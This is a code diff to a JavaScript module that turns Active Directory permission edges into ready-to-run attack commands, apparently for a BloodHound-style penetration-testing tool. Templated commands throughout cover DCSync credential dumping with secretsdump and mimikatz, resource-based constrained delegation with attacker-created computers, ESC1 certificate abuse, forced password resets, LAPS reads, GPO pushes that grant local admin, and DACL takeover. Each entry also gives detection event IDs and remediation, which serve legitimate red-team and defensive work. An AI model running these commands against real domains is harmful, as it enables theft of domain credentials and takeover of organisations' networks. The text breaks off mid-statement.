@@ -24,6 +24,9 @@ function domainDN(dom) {
 function targetIdentity(tgtName, tgtKind, dom) {
   if (tgtKind === "Computer") return computerSam(tgtName);
   if (tgtKind === "Domain") return domainDN(dom);
+  if (["GPO", "CertTemplate", "OU", "Container", "Site", "EnterpriseCA"].includes(tgtKind)) {
+    return `<DN of ${stripDomain(tgtName)}>`;
+  }
   return stripDomain(tgtName);
 }
 
@@ -122,8 +125,10 @@ export const EDGE_INTEL = {
     mitre: "T1003.006 (DRSUAPI Replication Privilege)",
     summary: "Principal holds DS-Replication-Get-Changes on the Domain object. Combined with GetChangesAll (or GetChangesInFilteredSet for RODC), enables full DCSync.",
     linuxAbuse: ({ srcSam, dom, dc }) =>
-      `# Requires both GetChanges + GetChangesAll for full NTDS dump:\nimpacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
+      `# Needs both GetChanges and GetChangesAll on the domain root for full NTDS dump\n` +
+      `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
     windowsAbuse: ({ dom }) =>
+      `# Needs both GetChanges and GetChangesAll on the domain root\n` +
       `lsadump::dcsync /domain:${dom} /user:krbtgt`,
     opsec: "Single GetChanges ACE alone cannot replicate secrets without GetChangesAll; when combined, logs Event ID 4662 (1131f6ad / 1131f6aa).",
     remediation: "Audit domain root replication ACEs and revoke DS-Replication-Get-Changes from non-DC accounts.",
@@ -135,8 +140,10 @@ export const EDGE_INTEL = {
     mitre: "T1003.006 (DRSUAPI Replication Privilege)",
     summary: "Principal holds DS-Replication-Get-Changes-All on the Domain object, permitting secret replication alongside GetChanges.",
     linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# Needs both GetChanges and GetChangesAll on the domain root for full NTDS dump\n` +
       `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
     windowsAbuse: ({ dom }) =>
+      `# Needs both GetChanges and GetChangesAll on the domain root\n` +
       `lsadump::dcsync /domain:${dom} /user:Administrator`,
     opsec: "Generates DRSUAPI GetNCChanges Event ID 4662 with GUID 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2.",
     remediation: "Revoke DS-Replication-Get-Changes-All from non-Domain Controller principals on domain root.",
@@ -168,9 +175,11 @@ export const EDGE_INTEL = {
     mitre: "T1021.001 (Remote Desktop Protocol)",
     summary: "Principal belongs to Remote Desktop Users or holds RDP logon permission on the target host.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Connect over RDP with password\n` +
       `xfreerdp3 /v:${stripDomain(tgtName)} /u:'${srcSam}' /d:${dom} /p:'<pass>' /cert:ignore\n` +
       `# Or Pass-the-Hash (Restricted Admin mode):\nxfreerdp3 /v:${stripDomain(tgtName)} /u:'${srcSam}' /d:${dom} /pth:<nt_hash>`,
     windowsAbuse: ({ tgtName }) =>
+      `# Open an interactive Remote Desktop session\n` +
       `mstsc.exe /v:${stripDomain(tgtName)}`,
     opsec: "Interactive RDP generates Logon Type 10 (Event ID 4624) and TerminalServices Session Manager events (Event ID 21/25).",
     remediation: "Restrict Remote Desktop Users to dedicated jumpbox/server administration groups and require NLA + Tiered MFA.",
@@ -182,9 +191,12 @@ export const EDGE_INTEL = {
     mitre: "T1021.006 (Windows Remote Management)",
     summary: "Principal holds WinRM / PowerShell Remoting execution privileges on the target computer.",
     linuxAbuse: ({ srcSam, tgtName }) =>
+      `# Interactive WinRM shell\n` +
       `evil-winrm -i ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>'\n` +
+      `# Or run a single command via NetExec\n` +
       `nxc winrm ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' -X whoami`,
     windowsAbuse: ({ tgtName }) =>
+      `# Open a remote PowerShell session\n` +
       `Enter-PSSession -ComputerName '${stripDomain(tgtName)}'`,
     opsec: "Generates WinRM Event IDs 91/168 and PowerShell ScriptBlock Logging (Event ID 4104).",
     remediation: "Restrict Remote Management Users group and enforce JEA (Just Enough Administration) endpoints.",
@@ -196,8 +208,10 @@ export const EDGE_INTEL = {
     mitre: "T1021.003 (Distributed Component Object Model)",
     summary: "Principal is allowed to instantiate DCOM objects remotely on the target host for lateral movement.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Execute commands remotely over DCOM (MMC20)\n` +
       `impacket-dcomexec '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -object MMC20`,
     windowsAbuse: ({ tgtName }) =>
+      `# Invoke ExecuteShellCommand via remote DCOM\n` +
       `$com = [Type]::GetTypeFromProgID("MMC20.Application","${stripDomain(tgtName)}"); $obj = [Activator]::CreateInstance($com); $obj.Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c whoami","7")`,
     opsec: "Spawns child processes from mmc.exe / wmiprvse.exe / dllhost.exe under Logon Type 3 (Network).",
     remediation: "Remove unauthorized principals from Distributed COM Users and tighten DCOM launch/activation permissions via Component Services.",
@@ -228,22 +242,25 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
       const tgtClean = stripDomain(tgtName);
       if (tgtKind === "Domain") {
-        return `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`;
+        return `# Dump NTDS secrets via DCSync\n` +
+          `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`;
       }
       if (tgtKind === "Computer") {
         const shortHost = samFromPrincipal(tgtName).split(".")[0];
-        return `nxc smb ${tgtClean} -u '${srcSam}' -p '<pass>' --laps\n` +
+        return `# Read LAPS local administrator password\n` +
+          `nxc smb ${tgtClean} -u '${srcSam}' -p '<pass>' --laps\n` +
           `# Or with Impacket:\n` +
           `impacket-GetLAPSPassword -computer '${shortHost}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
       }
-      return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${tgtClean}' 'TempP@ss2026!'\n` +
+      return `# Force-reset the target account's password\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${tgtClean}' '<new_pass>'\n` +
         `# Or with Impacket:\n` +
-        `impacket-changepasswd '${dom}/${tgtClean}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass 'TempP@ss2026!'`;
+        `impacket-changepasswd '${dom}/${tgtClean}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass '<new_pass>'`;
     },
     windowsAbuse: ({ tgtName, tgtKind, dom }) => {
       const tgtClean = stripDomain(tgtName);
-      if (tgtKind === "Domain") return `lsadump::dcsync /domain:${dom} /user:krbtgt`;
-      return `Set-DomainUserPassword -Identity '${tgtClean}' -AccountPassword (ConvertTo-SecureString 'TempP@ss2026!' -AsPlainText -Force)`;
+      if (tgtKind === "Domain") return `# Replicate secrets via DCSync\nlsadump::dcsync /domain:${dom} /user:krbtgt`;
+      return `# Force-reset the target account's password\nSet-DomainUserPassword -Identity '${tgtClean}' -AccountPassword (ConvertTo-SecureString '<new_pass>' -AsPlainText -Force)`;
     },
     opsec: "Generates Event ID 4724 (password reset) or Event ID 4662 (DRSUAPI replication / LAPS read).",
     remediation: "Replace All-Extended-Rights ACE with explicit minimal rights (if any).",
@@ -256,14 +273,24 @@ export const EDGE_INTEL = {
     summary: "Permits writing msDS-AllowedToActOnBehalfOfOtherIdentity on the target computer to execute Resource-Based Constrained Delegation (RBCD).",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
       const comp = computerSam(tgtName);
-      return `impacket-addcomputer -computer-name 'EVILPC$' -computer-pass 'Pass123!' -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
-        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' 'EVILPC$'\n` +
-        `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/EVILPC$:Pass123!'`;
+      return `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0 or an owned computer hash)\n` +
+        `impacket-addcomputer -computer-name '<evilpc$>' -computer-pass '<evil_pass>' -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
+        `# Step 2: Allow the attacker computer to delegate to the target\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' '<evilpc$>'\n` +
+        `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+        `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
+        `# Cleanup: remove the RBCD entry\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'`;
     },
     windowsAbuse: ({ tgtName }) =>
-      `New-MachineAccount -MachineAccount EVILPC -Password (ConvertTo-SecureString 'Pass123!' -AsPlainText -Force)\n` +
-      `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer 'EVILPC')\n` +
-      `Rubeus.exe s4u /user:EVILPC$ /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt`,
+      `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0)\n` +
+      `New-MachineAccount -MachineAccount '<evilpc>' -Password (ConvertTo-SecureString '<evil_pass>' -AsPlainText -Force)\n` +
+      `# Step 2: Allow the attacker computer to delegate to the target\n` +
+      `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
+      `# Step 3: Request an S4U service ticket as Administrator\n` +
+      `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt\n` +
+      `# Cleanup: clear the RBCD attribute\n` +
+      `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear PrincipalsAllowedToDelegateToAccount`,
     opsec: "Triggers Event ID 4741 (machine account created) + 5136 (msDS-AllowedToActOnBehalfOfOtherIdentity) + 4769 S4U2Proxy.",
     remediation: "Set ms-DS-MachineAccountQuota = 0 and revoke msDS-AllowedToActOnBehalfOfOtherIdentity write ACEs.",
     references: ["BloodHound CE Edge: WriteAccountRestrictions"]
@@ -350,26 +377,40 @@ export const EDGE_INTEL = {
       const ov = aclTargetOverride(ctx, false);
       if (ov) return ov;
       if (tgtKind === "Group") {
-        return `# Add controlled account to target group\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`;
+        return `# Add controlled account to target group\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'\n` +
+          `# Cleanup: remove the added member\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove groupMember '${tgtClean}' '${srcSam}'`;
       }
       if (tgtKind === "Computer") {
         const comp = computerSam(tgtName);
-        return `# Step 1: Create attacker computer & configure RBCD\n` +
-          `impacket-addcomputer -computer-name 'EVILPC$' -computer-pass 'Pass123!' -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
-          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' 'EVILPC$'\n` +
-          `# Step 2: Impersonate Administrator to target\n` +
-          `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/EVILPC$:Pass123!'`;
+        return `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0 or an owned computer hash)\n` +
+          `impacket-addcomputer -computer-name '<evilpc$>' -computer-pass '<evil_pass>' -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
+          `# Step 2: Configure RBCD on the target\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' '<evilpc$>'\n` +
+          `# Step 3: Impersonate Administrator to target\n` +
+          `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
+          `# Cleanup: remove the RBCD entry\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'`;
       }
       if (tgtKind === "GPO") {
         return `# Push immediate scheduled task to OU computers via GPO\npygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`;
       }
       if (tgtKind === "CertTemplate") {
-        return `# Convert template into ESC1 & enroll as Administrator\ncertipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-default-configuration\ncertipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tgtClean}' -upn 'administrator@${dom}'`;
+        return `# Step 1: Back up & convert template into ESC1\n` +
+          `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-default-configuration\n` +
+          `# Step 2: Enroll as Administrator\n` +
+          `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tgtClean}' -upn 'administrator@${dom}'\n` +
+          `# Cleanup: restore original template configuration\n` +
+          `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-configuration ${tgtClean}.json`;
       }
       if (tgtKind === "Domain") {
-        return `# Step 1: Grant DCSync & Step 2: Dump NTDS\n` +
+        return `# Step 1: Grant DCSync\n` +
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add dcsync '${srcSam}'\n` +
-          `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`;
+          `# Step 2: Dump NTDS secrets\n` +
+          `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm\n` +
+          `# Cleanup: revoke DCSync rights\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove dcsync '${srcSam}'`;
       }
       return `# Option A (stealthy): Shadow Credentials (PKINIT)\n` +
         `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtClean}'\n` +
@@ -377,18 +418,42 @@ export const EDGE_INTEL = {
         `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --request-user '${tgtClean}'`;
     },
     windowsAbuse: (ctx) => {
-      const { srcSam, tgtName, tgtKind } = ctx;
+      const { srcSam, tgtName, tgtKind, dom } = ctx;
       const tgtClean = stripDomain(tgtName);
       const ov = aclTargetOverride(ctx, true);
       if (ov) return ov;
       if (tgtKind === "Group") {
-        return `Add-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`;
+        return `# Add controlled account to target group\n` +
+          `Add-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'\n` +
+          `# Cleanup: remove the added member\n` +
+          `Remove-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`;
       }
       if (tgtKind === "Computer") {
-        return `New-MachineAccount -MachineAccount EVILPC -Password (ConvertTo-SecureString 'Pass123!' -AsPlainText -Force)\nSet-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer 'EVILPC')`;
+        return `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0)\n` +
+          `New-MachineAccount -MachineAccount '<evilpc>' -Password (ConvertTo-SecureString '<evil_pass>' -AsPlainText -Force)\n` +
+          `# Step 2: Configure RBCD on the target\n` +
+          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
+          `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+          `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
+          `# Cleanup: clear the RBCD attribute\n` +
+          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear PrincipalsAllowedToDelegateToAccount`;
       }
       if (tgtKind === "GPO") {
-        return `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`;
+        return `# Push a scheduled task to linked computers via GPO\nSharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`;
+      }
+      if (tgtKind === "Domain") {
+        return `# Step 1: Grant DCSync on the domain root\n` +
+          `Add-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync\n` +
+          `# Step 2: Replicate secrets via Mimikatz\n` +
+          `lsadump::dcsync /domain:${dom} /user:krbtgt\n` +
+          `# Cleanup: remove the added DCSync ACE\n` +
+          `Remove-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync`;
+      }
+      if (tgtKind === "CertTemplate") {
+        return `# Step 1: Grant full control on the template if needed, then convert to ESC1 and enroll\n` +
+          `Add-DomainObjectAcl -TargetIdentity '${tgtClean}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
+          `# Step 2: Request an Administrator certificate (after setting EnrolleeSuppliesSubject)\n` +
+          `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${tgtClean} /altname:administrator@${dom}`;
       }
       return `# Shadow Credentials via Whisker or Targeted Kerberoast\nWhisker.exe add /target:${tgtClean}\nSet-DomainObject -Identity '${tgtClean}' -Set @{serviceprincipalname='http/svc'}`;
     },
@@ -409,17 +474,41 @@ export const EDGE_INTEL = {
       if (ov) return `# Step 1: Grant yourself control of the DACL\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n# Step 2: Abuse that control\n${ov}`;
       const followUp = tgtKind === "Group"
         ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`
-        : (tgtKind === "Domain"
+        : tgtKind === "Domain"
           ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add dcsync '${srcSam}'`
-          : `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtAcct}'`);
+          : tgtKind === "GPO"
+            ? `pygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`
+            : tgtKind === "CertTemplate"
+              ? `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-default-configuration`
+              : tgtKind === "Computer"
+                ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${tgtAcct}' '<evilpc$>'`
+                : `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtAcct}'`;
       return `# Step 1: Grant GenericAll on target DACL\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
         `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
-        `# Step 2: Execute target privilege\n${followUp}`;
+        `# Step 2: Execute target privilege\n${followUp}\n` +
+        `# Cleanup: remove the added GenericAll ACE\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`;
     },
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `Add-DomainObjectAcl -TargetIdentity '${stripDomain(tgtName)}' -PrincipalIdentity '${srcSam}' -Rights All`,
+    windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) => {
+      const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
+      const tgtClean = stripDomain(tgtName);
+      const step2 = tgtKind === "Domain"
+        ? `lsadump::dcsync /domain:${dom} /user:krbtgt`
+        : tgtKind === "Group"
+          ? `Add-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`
+          : tgtKind === "Computer"
+            ? `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')`
+            : tgtKind === "GPO"
+              ? `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`
+              : `Whisker.exe add /target:${tgtAcct}`;
+      return `# Step 1: Grant yourself FullControl on the target DACL\n` +
+        `Add-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
+        `# Step 2: Abuse that control\n${step2}\n` +
+        `# Cleanup: remove the added ACE\n` +
+        `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All`;
+    },
     opsec: "Triggers Event ID 5136 (ntSecurityDescriptor attribute modified) and Event ID 4670 (Permissions on an object were changed).",
     remediation: "Revoke WriteDacl permission for non-Tier-0 principals and audit AdminSDHolder protected objects.",
     references: ["BloodHound CE Edge: WriteDacl", "MITRE ATT&CK T1222.001"]
@@ -438,10 +527,19 @@ export const EDGE_INTEL = {
         `# Step 2: Grant GenericAll & restore owner if needed\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
+        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `# Cleanup: restore the original owner\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtAcct}' '<original_owner>'`;
     },
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `Set-DomainObjectOwner -Identity '${stripDomain(tgtName)}' -OwnerIdentity '${srcSam}'\nAdd-DomainObjectAcl -TargetIdentity '${stripDomain(tgtName)}' -PrincipalIdentity '${srcSam}' -Rights All`,
+    windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) => {
+      const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
+      return `# Step 1: Take ownership of the target\n` +
+        `Set-DomainObjectOwner -Identity '${tgtAcct}' -OwnerIdentity '${srcSam}'\n` +
+        `# Step 2: Grant FullControl via implicit WRITE_DAC\n` +
+        `Add-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
+        `# Cleanup: restore the original owner\n` +
+        `Set-DomainObjectOwner -Identity '${tgtAcct}' -OwnerIdentity '<original_owner>'`;
+    },
     opsec: "Emits Event ID 5136 / 4670 when nTSecurityDescriptor Owner changes. High-severity alert on Tier-0 groups, GPOs, or templates.",
     remediation: "Restore Tier-0 owner (Domain Admins / Enterprise Admins) and remove WriteOwner ACE from non-privileged principals.",
     references: ["BloodHound CE Edge: WriteOwner"]
@@ -453,12 +551,20 @@ export const EDGE_INTEL = {
     summary: "Principal already owns the target AD object, granting implicit READ_CONTROL and WRITE_DAC rights to modify its permissions regardless of explicit deny ACEs.",
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
       const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
-      return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
+      return `# Grant yourself FullControl using implicit owner WRITE_DAC\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
+        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `# Cleanup: remove the added GenericAll ACE\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`;
     },
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `Add-DomainObjectAcl -TargetIdentity '${stripDomain(tgtName)}' -PrincipalIdentity '${srcSam}' -Rights All`,
+    windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) => {
+      const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
+      return `# Grant yourself FullControl using implicit owner WRITE_DAC\n` +
+        `Add-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
+        `# Cleanup: remove the added ACE\n` +
+        `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All`;
+    },
     opsec: "DACL update triggers Event ID 5136 / 4670.",
     remediation: "Reassign object owner to Domain Admins or Enterprise Admins.",
     references: ["BloodHound CE Edge: Owns"]
@@ -474,34 +580,67 @@ export const EDGE_INTEL = {
       const ov = aclTargetOverride(ctx, false);
       if (ov) return ov;
       if (tgtKind === "Group") {
-        return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`;
+        return `# Add controlled account to target group\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'\n` +
+          `# Cleanup: remove the added member\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove groupMember '${tgtClean}' '${srcSam}'`;
       }
       if (tgtKind === "GPO") {
-        return `pygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`;
+        return `# Push immediate scheduled task to OU computers via GPO\npygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`;
       }
       if (tgtKind === "CertTemplate") {
-        return `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-default-configuration\n` +
-          `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tgtClean}' -upn 'administrator@${dom}'`;
+        return `# Step 1: Back up & convert template into ESC1\n` +
+          `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-default-configuration\n` +
+          `# Step 2: Enroll as Administrator\n` +
+          `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tgtClean}' -upn 'administrator@${dom}'\n` +
+          `# Cleanup: restore original template configuration\n` +
+          `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tgtClean}' -write-configuration ${tgtClean}.json`;
       }
       if (tgtKind === "Domain") {
-        return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add dcsync '${srcSam}'\n` +
-          `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`;
+        return `# Grant DCSync and dump NTDS\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add dcsync '${srcSam}'\n` +
+          `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm\n` +
+          `# Cleanup: revoke DCSync rights\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove dcsync '${srcSam}'`;
       }
       if (tgtKind === "Computer") {
-        return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${computerSam(tgtName)}' 'EVILPC$'\n` +
-          `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/EVILPC$:Pass123!'`;
+        return `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0 or an owned computer hash)\n` +
+          `impacket-addcomputer -computer-name '<evilpc$>' -computer-pass '<evil_pass>' -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'\n` +
+          `# Step 2: Configure RBCD on the target\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${computerSam(tgtName)}' '<evilpc$>'\n` +
+          `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+          `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
+          `# Cleanup: remove the RBCD entry\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${computerSam(tgtName)}' '<evilpc$>'`;
       }
-      return `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtClean}'\n` +
